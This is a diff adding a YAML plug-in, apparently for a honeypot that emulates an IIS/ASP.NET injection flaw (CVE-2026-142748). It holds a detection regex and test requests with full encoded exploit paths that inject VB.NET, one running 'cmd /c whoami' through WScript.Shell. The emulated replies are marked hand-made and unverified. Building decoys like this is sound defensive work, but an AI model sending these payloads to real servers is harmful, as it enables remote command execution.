@@ -1,0 +1,47 @@
+# IIS and ASP.NET, NemesIIS module (CVE-2026-142748).
+# Requests are matched on TrustedSec's signs (three-dot segments, WinSxS aspnet_webadmin, encoded
+# Unicode quotes or line separators). The sandboxed engine reads the injected VB.NET and emulates
+# its effects: headers, Response.Write, commands through the Windows shell emulator, file writes
+# into the session overlay. Nothing is compiled or run.
+# GATED: replies are hand-made, not lab recordings (plan: "not enabled until responses are recorded
+# from a lab install"). Do not add this plug-in to a persona until they are.
+name: iis-nemesiis
+category: web-service
+delay:
+  base: {1: 0.2, 2: 0.4}
+  growth: {1: 0.1, 2: 0.2}
+stage_map:
+  nemesiis.probe: 0
+  nemesiis.inject: 1
+  nemesiis.command: 2
+  nemesiis.discover: 3
+  nemesiis.lateral: 4
+modules:
+  - name: nemesiis
+    cve: CVE-2026-142748
+    match: {path_regex: '(?i)winsxs|aspnet_webadmin|(^|/)\.{3,}(/|$)'}
+    trigger: nemesiis
+    respond:
+      kind: vbinject
+      error_file: runtime_error.html
+tests:
+  - name: the researchers' demonstration returns X-Marker
+    steps:
+      - request: {path: "/(S(ab12cd34ef56gh78))/x%E2%80%9C%E2%80%A8Response.AddHeader(%22X-Marker%22,%22nemesiis%22)%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2/default.aspx"}
+        expect: {status: 200, header: {X-Marker: nemesiis}, stage: 1}
+  - name: a scanner's random value is echoed
+    steps:
+      - request: {path: "/(S(ab12cd34ef56gh78))/x%E2%80%9C%E2%80%A8Response.Write(%22Lb93kQ%22%20%26%20%22x1%22)%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2/default.aspx"}
+        expect: {body_equals: Lb93kQx1}
+  - name: command output comes from the Windows shell emulator as the app pool account
+    steps:
+      - request: {path: "/(S(ab12cd34ef56gh78))/x%E2%80%9C%E2%80%A8Response.Write(CreateObject(%22WScript.Shell%22).Exec(%22cmd%20/c%20whoami%22).StdOut.ReadAll())%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2/default.aspx"}
+        expect: {status: 200, contains: ["iis apppool\\bwpay"], stage: 3}
+  - name: signs without a breakout are only a probe
+    steps:
+      - request: {path: "/(S(ab12cd34ef56gh78))/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2/default.aspx"}
+        expect: {status: 404, stage: 0}
+  - name: a WinSxS name from another Windows build is not on this host
+    steps:
+      - request: {path: "/(X(A))/x%E2%80%9C%E2%80%A8Response.AddHeader(%22X-Marker%22,%22nemesiis%22)%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx"}
+        expect: {status: 404, stage: 0}
